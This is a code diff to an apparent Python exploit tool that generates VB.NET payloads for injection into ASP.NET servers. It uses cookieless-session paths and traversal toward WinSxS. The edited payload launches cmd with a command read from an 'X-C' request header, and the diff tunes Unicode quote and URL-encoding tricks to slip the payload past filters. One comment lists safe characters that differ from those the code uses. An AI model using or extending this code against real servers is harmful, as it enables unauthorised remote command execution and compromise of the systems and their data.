@@ -46,6 +46,7 @@ BANNER = f"""
 
 # ── Unicode ─────────────────────────────────────────────
 UQ  = "\u201d"     # ”
+LQ  = "\u201c"     # " (left quote)
 UQ2 = "\uff02"     # fullwidth "
 LS  = "\u2028"     # line separator
 LS2 = "\u2029"     # paragraph separator
@@ -304,7 +305,7 @@ def vb_spawn(nonce="", quote=UQ, sep=LS):
         f'#If P=0{sep}'
         f'End Sub{sep}'
         f'Shared Sub New{sep}'
-        f'Diagnostics.Process.Start(New Diagnostics.ProcessStartInfo({quote}cmd{quote},HttpContext.Current.Request.Headers({quote}X-C{quote}))With{{.UseShellExecute=False}}).WaitForExit(){sep}'
+        f'Diagnostics.Process.Start(New Diagnostics.ProcessStartInfo({LQ}cmd{quote},HttpContext.Current.Request.Headers({LQ}X-C{quote}))With{{.UseShellExecute=False}}).WaitForExit(){sep}'
         f'End Sub{sep}'
         f'Sub R(__ctrl){sep}'
         f'#Const P=1{sep}'
@@ -333,8 +334,9 @@ def vb_read(nonce="", quote=UQ, sep=LS):
 
 def build_path_dinosn(vb, winsxs_dir, nonce=""):
     """dinosn path: /... traversal to WinSxS, body marker."""
-    # Don't encode colon (AabyssZG style)
-    enc = urllib.parse.quote(vb, safe=":")
+    # AabyssZG style: don't encode these chars
+    # safe chars: : , ) = ( . { } 
+    enc = urllib.parse.quote(vb, safe=":,)=('")
     pad = "s" * 42
     return (
         f"/(X(A))/{enc}"
